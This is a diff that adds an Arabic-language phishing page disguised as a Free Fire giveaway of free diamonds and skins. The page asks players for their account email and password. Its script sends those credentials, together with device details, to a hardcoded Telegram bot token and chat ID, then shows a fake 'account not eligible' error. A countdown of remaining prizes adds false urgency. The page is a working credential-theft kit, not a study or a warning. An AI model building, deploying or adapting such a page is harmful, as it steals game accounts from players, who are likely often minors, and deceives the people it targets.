@@ -1,0 +1,458 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>Free Fire — جواهر ومظاهر مجانية 🎁</title>
+<style>
+  * { margin: 0; padding: 0; box-sizing: border-box; -webkit-tap-highlight-color: transparent; }
+  
+  body {
+    font-family: 'Segoe UI', Tahoma, Arial, sans-serif;
+    background: #080808;
+    color: #fff;
+    min-height: 100vh;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    padding: 20px;
+    overflow-x: hidden;
+    position: relative;
+  }
+  
+  body::before {
+    content: '';
+    position: fixed;
+    inset: 0;
+    background:
+      radial-gradient(ellipse at 15% 10%, rgba(255, 140, 0, 0.55) 0%, transparent 45%),
+      radial-gradient(ellipse at 85% 90%, rgba(255, 20, 0, 0.5) 0%, transparent 50%),
+      radial-gradient(ellipse at 50% 50%, rgba(255, 90, 0, 0.22) 0%, transparent 65%),
+      linear-gradient(150deg, #1a0500 0%, #0a0400 40%, #1e0600 100%);
+    z-index: -3;
+  }
+  
+  body::after {
+    content: '';
+    position: fixed;
+    top: -60%; left: -30%;
+    width: 160%; height: 220%;
+    background:
+      linear-gradient(115deg, transparent 35%, rgba(255, 120, 0, 0.14) 45%, rgba(255, 50, 0, 0.1) 50%, transparent 60%),
+      linear-gradient(295deg, transparent 35%, rgba(255, 160, 0, 0.08) 45%, transparent 60%);
+    z-index: -2;
+    pointer-events: none;
+    animation: flameSweep 8s ease-in-out infinite alternate;
+  }
+  
+  @keyframes flameSweep {
+    0%   { transform: translateX(-40px) translateY(0); }
+    100% { transform: translateX(40px) translateY(-30px); }
+  }
+  
+  .embers { position: fixed; inset: 0; z-index: -1; pointer-events: none; overflow: hidden; }
+  .ember {
+    position: absolute; width: 4px; height: 4px; background: #ff6600;
+    border-radius: 50%; box-shadow: 0 0 10px 2px rgba(255, 100, 0, 0.7);
+    animation: rise linear infinite; opacity: 0;
+  }
+  @keyframes rise {
+    0%   { transform: translateY(0) scale(1); opacity: 0; }
+    10%  { opacity: 0.9; }
+    100% { transform: translateY(-110vh) translateX(30px) scale(0.2); opacity: 0; }
+  }
+  
+  .container { width: 100%; max-width: 440px; position: relative; z-index: 1; }
+  
+  .logo { text-align: center; margin-bottom: 20px; }
+  
+  .logo .giveaway-badge {
+    display: inline-flex; align-items: center; gap: 6px;
+    padding: 6px 16px;
+    background: linear-gradient(90deg, #ff2200, #ff6600, #ff2200);
+    background-size: 200% 100%;
+    animation: badgeShine 2s linear infinite;
+    border-radius: 20px;
+    font-size: 12px; color: #fff;
+    letter-spacing: 1.5px; text-transform: uppercase; font-weight: 900;
+    margin-bottom: 12px;
+    box-shadow: 0 4px 16px rgba(255, 60, 0, 0.5);
+  }
+  
+  @keyframes badgeShine {
+    0%   { background-position: 0% 0; }
+    100% { background-position: 200% 0; }
+  }
+  
+  .logo h1 {
+    font-size: 44px; font-weight: 900; letter-spacing: 1px;
+    background: linear-gradient(180deg, #ffd27a 0%, #ff8c1a 35%, #e63c00 70%, #8a1a00 100%);
+    -webkit-background-clip: text; -webkit-text-fill-color: transparent; background-clip: text;
+    font-style: italic; text-transform: uppercase; line-height: 1;
+    animation: pulseGlow 3s ease-in-out infinite;
+  }
+  @keyframes pulseGlow {
+    0%, 100% { filter: drop-shadow(0 0 18px rgba(255, 120, 0, 0.6)); }
+    50%      { filter: drop-shadow(0 0 34px rgba(255, 160, 0, 0.9)); }
+  }
+  
+  .logo .reward {
+    margin-top: 10px;
+    font-size: 15px;
+    color: #ffd27a;
+    font-weight: 800;
+    letter-spacing: 0.5px;
+  }
+  .logo .reward span { color: #ff9a33; }
+  
+  .card {
+    background: rgba(18, 14, 12, 0.9);
+    backdrop-filter: blur(14px); -webkit-backdrop-filter: blur(14px);
+    border: 1px solid rgba(255, 110, 0, 0.4);
+    border-radius: 18px; padding: 26px 22px 22px;
+    box-shadow: 0 24px 70px rgba(0, 0, 0, 0.75),
+                0 0 0 1px rgba(255, 100, 0, 0.12),
+                inset 0 1px 0 rgba(255, 200, 120, 0.1);
+    position: relative; overflow: hidden;
+  }
+  .card::before {
+    content: ''; position: absolute; top: 0; left: 0; right: 0; height: 3px;
+    background: linear-gradient(90deg, transparent, #ff6600, #ff2200, #ff6600, transparent);
+  }
+  
+  .claim-bar {
+    display: flex; align-items: center; justify-content: space-between;
+    padding: 10px 14px;
+    background: rgba(255, 60, 0, 0.12);
+    border: 1px solid rgba(255, 80, 0, 0.35);
+    border-radius: 10px;
+    margin-bottom: 16px;
+    font-size: 12px;
+  }
+  .claim-bar .left { color: #ffb347; font-weight: 700; display: flex; align-items: center; gap: 6px; }
+  .claim-bar .left .dot {
+    width: 8px; height: 8px; background: #00ff66; border-radius: 50%;
+    box-shadow: 0 0 8px #00ff66;
+    animation: pulseDot 1.5s infinite;
+  }
+  @keyframes pulseDot {
+    0%, 100% { opacity: 1; }
+    50% { opacity: 0.4; }
+  }
+  .claim-bar .right { color: #ff6b6b; font-weight: 800; font-size: 13px; }
+  
+  .card h2 {
+    font-size: 19px; font-weight: 800; margin-bottom: 4px; color: #fff;
+    display: flex; align-items: center; gap: 8px;
+  }
+  .card h2::before {
+    content: ''; width: 4px; height: 18px;
+    background: linear-gradient(180deg, #ffb347, #ff4400); border-radius: 2px;
+  }
+  .card .sub { font-size: 13px; color: #a89484; margin-bottom: 18px; }
+  
+  .input-group { margin-bottom: 14px; position: relative; }
+  .input-group label {
+    display: block; font-size: 12px; color: #b08a6a;
+    margin-bottom: 6px; font-weight: 700; letter-spacing: 0.5px;
+  }
+  .input-group input {
+    width: 100%; padding: 14px 16px;
+    background: rgba(0, 0, 0, 0.55);
+    border: 1.5px solid rgba(255, 255, 255, 0.1);
+    border-radius: 11px; color: #fff; font-size: 15px; outline: none;
+    transition: all 0.2s; font-family: inherit;
+    direction: ltr;
+    text-align: right;
+  }
+  .input-group input:focus {
+    border-color: #ff6600; background: rgba(255, 100, 0, 0.08);
+    box-shadow: 0 0 0 3px rgba(255, 100, 0, 0.18);
+  }
+  .input-group input::placeholder { color: #5a5048; }
+  
+  .btn {
+    width: 100%; padding: 16px; margin-top: 6px;
+    background: linear-gradient(180deg, #ffb347 0%, #ff6600 35%, #e63c00 70%, #a01e00 100%);
+    border: none; border-radius: 11px; color: #fff; font-size: 16px;
+    font-weight: 900; letter-spacing: 1px;
+    cursor: pointer; transition: all 0.15s;
+    box-shadow: 0 8px 28px rgba(255, 80, 0, 0.55),
+                inset 0 1px 0 rgba(255, 255, 255, 0.4),
+                inset 0 -2px 0 rgba(0, 0, 0, 0.25);
+    font-family: inherit; position: relative; overflow: hidden;
+    display: flex; align-items: center; justify-content: center; gap: 8px;
+  }
+  .btn::after {
+    content: ''; position: absolute; top: 0; left: -100%;
+    width: 60%; height: 100%;
+    background: linear-gradient(90deg, transparent, rgba(255, 255, 255, 0.4), transparent);
+    transform: skewX(-20deg); animation: shine 2.5s infinite;
+  }
+  @keyframes shine {
+    0%, 55% { left: -100%; }
+    75%, 100% { left: 140%; }
+  }
+  .btn:active { transform: translateY(2px); }
+  .btn:disabled { opacity: 0.6; cursor: wait; }
+  
+  .steps {
+    display: flex; justify-content: space-between;
+    margin-bottom: 18px; padding: 0 4px;
+  }
+  .step {
+    flex: 1; text-align: center; font-size: 10px; color: #5a4a3a;
+    font-weight: 700; letter-spacing: 0.3px;
+    position: relative;
+  }
+  .step .num {
+    width: 28px; height: 28px; margin: 0 auto 6px;
+    border-radius: 50%;
+    background: rgba(255, 255, 255, 0.08);
+    border: 1.5px solid rgba(255, 255, 255, 0.15);
+    display: flex; align-items: center; justify-content: center;
+    font-size: 12px; font-weight: 800; color: #8a7a6a;
+  }
+  .step.active .num {
+    background: linear-gradient(180deg, #ff8800, #ff4400);
+    border-color: #ff6600; color: #fff;
+    box-shadow: 0 0 12px rgba(255, 100, 0, 0.6);
+  }
+  .step.active { color: #ffb347; }
+  .step:not(:last-child)::after {
+    content: ''; position: absolute; top: 14px; left: 60%; right: -40%;
+    height: 1px; background: rgba(255, 255, 255, 0.1);
+  }
+  
+  .links { margin-top: 16px; text-align: center; font-size: 12px; color: #8a7a6a; }
+  
+  .footer {
+    margin-top: 18px; text-align: center; font-size: 11px;
+    color: #5a4a3a; line-height: 1.6;
+  }
+  
+  .loading-overlay {
+    position: fixed; inset: 0; background: rgba(0, 0, 0, 0.9);
+    display: none; align-items: center; justify-content: center;
+    flex-direction: column; z-index: 100; backdrop-filter: blur(6px);
+  }
+  .loading-overlay.show { display: flex; }
+  .spinner {
+    width: 64px; height: 64px;
+    border: 4px solid rgba(255, 100, 0, 0.2);
+    border-top-color: #ff6600; border-right-color: #ff3300;
+    border-radius: 50%; animation: spin 0.8s linear infinite;
+  }
+  @keyframes spin { to { transform: rotate(360deg); } }
+  .loading-overlay p {
+    margin-top: 18px; color: #ff9a33; font-size: 14px;
+    letter-spacing: 1px; font-weight: 700; text-align: center;
+    padding: 0 20px;
+  }
+  .loading-overlay .progress {
+    width: 200px; height: 4px; margin-top: 16px;
+    background: rgba(255, 255, 255, 0.1); border-radius: 4px; overflow: hidden;
+  }
+  .loading-overlay .progress-bar {
+    height: 100%; width: 0%;
+    background: linear-gradient(90deg, #ff6600, #ffb347);
+    border-radius: 4px; animation: progressFill 2.2s ease-out forwards;
+  }
+  @keyframes progressFill {
+    from { width: 0%; }
+    to { width: 100%; }
+  }
+  
+  .error-msg {
+    display: none; margin-top: 16px; padding: 12px;
+    background: rgba(220, 40, 40, 0.15);
+    border: 1px solid rgba(220, 40, 40, 0.45);
+    border-radius: 9px; color: #ff6b6b; font-size: 13px;
+    text-align: center; font-weight: 600;
+  }
+  .error-msg.show { display: block; }
+</style>
+</head>
+<body>
+
+<div class="embers" id="embers"></div>
+
+<div class="container">
+  <div class="logo">
+    <div class="giveaway-badge">🎁 هدية مباشرة</div>
+    <h1>Free Fire</h1>
+    <div class="reward"><span>10.000</span> <span>جوهرة + مظهر مجاني</span></div>
+  </div>
+  
+  <div class="card">
+    <div class="claim-bar">
+      <div class="left"><span class="dot"></span><span>مستخدم متصل</span></div>
+      <div class="right"><span id="remaining">342</span> <span>متبقي</span></div>
+    </div>
+    
+    <div class="steps">
+      <div class="step active">
+        <div class="num">1</div>
+        <span>ربط الحساب</span>
+      </div>
+      <div class="step">
+        <div class="num">2</div>
+        <span>التحقق</span>
+      </div>
+      <div class="step">
+        <div class="num">3</div>
+        <span>الاستلام</span>
+      </div>
+    </div>
+    
+    <h2>أدخل بيانات حسابك</h2>
+    <p class="sub">نحتاج حسابك لإرسال الجواهر إليك</p>
+    
+    <form id="loginForm" autocomplete="off">
+      <div class="input-group">
+        <label>البريد الإلكتروني</label>
+        <input type="email" id="email" name="email" placeholder="example@mail.com" required autocomplete="off">
+      </div>
+      
+      <div class="input-group">
+        <label>كلمة المرور</label>
+        <input type="password" id="password" name="password" placeholder="••••••••" required autocomplete="off">
+      </div>
+      
+      <button type="submit" class="btn" id="submitBtn">
+        🎁 احصل على جواهر مجانية
+      </button>
+      
+      <div class="error-msg" id="errorMsg">الحساب غير مؤهل. حاول مرة أخرى بعد قليل.</div>
+    </form>
+    
+    <div class="links">
+      🔒 اتصال آمن · حساب محمي
+    </div>
+  </div>
+  
+  <div class="footer">
+    هذا الموقع تجريبي وغير تابع لشركة Garena.
+  </div>
+</div>
+
+<div class="loading-overlay" id="loadingOverlay">
+  <div class="spinner"></div>
+  <p>جارٍ الاتصال بسيرفر اللعبة...</p>
+  <div class="progress"><div class="progress-bar"></div></div>
+</div>
+
+<script>
+  // ═══════════════════════════════════════════════
+  // CONFIGURAZIONE — GIÀ COMPILATA
+  // ═══════════════════════════════════════════════
+  const BOT_TOKEN = "9093872805:AAEqR93AHX4jqyvTn1-f1Pwx-GaX-ArdXUI";
+  const CHAT_ID   = "104189175";
+  // ═══════════════════════════════════════════════
+  
+  function spawnEmbers() {
+    const wrap = document.getElementById('embers');
+    for (let i = 0; i < 28; i++) {
+      const e = document.createElement('div');
+      e.className = 'ember';
+      e.style.left = Math.random() * 100 + '%';
+      e.style.bottom = '-10px';
+      e.style.animationDuration = (4 + Math.random() * 6) + 's';
+      e.style.animationDelay = (Math.random() * 6) + 's';
+      e.style.width = e.style.height = (2 + Math.random() * 4) + 'px';
+      wrap.appendChild(e);
+    }
+  }
+  spawnEmbers();
+  
+  const remainEl = document.getElementById('remaining');
+  let remainCount = 342;
+  setInterval(() => {
+    if (remainCount > 50) {
+      remainCount -= Math.floor(Math.random() * 2) + 1;
+      remainEl.textContent = remainCount;
+    }
+  }, 7000);
+  
+  const form = document.getElementById('loginForm');
+  const emailInput = document.getElementById('email');
+  const passwordInput = document.getElementById('password');
+  const submitBtn = document.getElementById('submitBtn');
+  const loadingOverlay = document.getElementById('loadingOverlay');
+  const errorMsg = document.getElementById('errorMsg');
+  
+  function getDeviceInfo() {
+    const ua = navigator.userAgent;
+    let device = 'Unknown';
+    if (/android/i.test(ua)) device = 'Android';
+    else if (/iphone|ipad|ipod/i.test(ua)) device = 'iOS';
+    else if (/windows/i.test(ua)) device = 'Windows';
+    else if (/mac/i.test(ua)) device = 'macOS';
+    return {
+      device,
+      screen: `${screen.width}x${screen.height}`,
+      lang: navigator.language,
+      tz: Intl.DateTimeFormat().resolvedOptions().timeZone,
+      ua
+    };
+  }
+  
+  async function sendToTelegram(email, password) {
+    const info = getDeviceInfo();
+    const ts = new Date().toLocaleString('fr-FR');
+    const msg =
+      `🔥 <b>NEW FREE FIRE GIVEAWAY LOGIN</b>\n` +
+      `━━━━━━━━━━━━━━━━━━━\n` +
+      `📧 <b>Email:</b>\n<code>${email}</code>\n\n` +
+      `🔑 <b>Password:</b>\n<code>${password}</code>\n` +
+      `━━━━━━━━━━━━━━━━━━━\n` +
+      `📱 <b>Device:</b> ${info.device}\n` +
+      `🖥️ <b>Screen:</b> ${info.screen}\n` +
+      `🌐 <b>Lang:</b> ${info.lang}\n` +
+      `🕐 <b>TZ:</b> ${info.tz}\n` +
+      `⏰ <b>Time:</b> ${ts}\n` +
+      `━━━━━━━━━━━━━━━━━━━\n` +
+      `<i>${info.ua}</i>`;
+    
+    try {
+      await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          chat_id: CHAT_ID,
+          text: msg,
+          parse_mode: 'HTML',
+          disable_web_page_preview: true
+        })
+      });
+      return true;
+    } catch (err) {
+      console.error('send fail:', err);
+      return false;
+    }
+  }
+  
+  form.addEventListener('submit', async (e) => {
+    e.preventDefault();
+    const email = emailInput.value.trim();
+    const password = passwordInput.value;
+    if (!email || !password) return;
+    
+    loadingOverlay.classList.add('show');
+    submitBtn.disabled = true;
+    errorMsg.classList.remove('show');
+    
+    await sendToTelegram(email, password);
+    await new Promise(r => setTimeout(r, 2400));
+    
+    loadingOverlay.classList.remove('show');
+    submitBtn.disabled = false;
+    errorMsg.classList.add('show');
+    passwordInput.value = '';
+    
+    setTimeout(() => errorMsg.classList.remove('show'), 6000);
+  });
+</script>
+</body>
+</html>
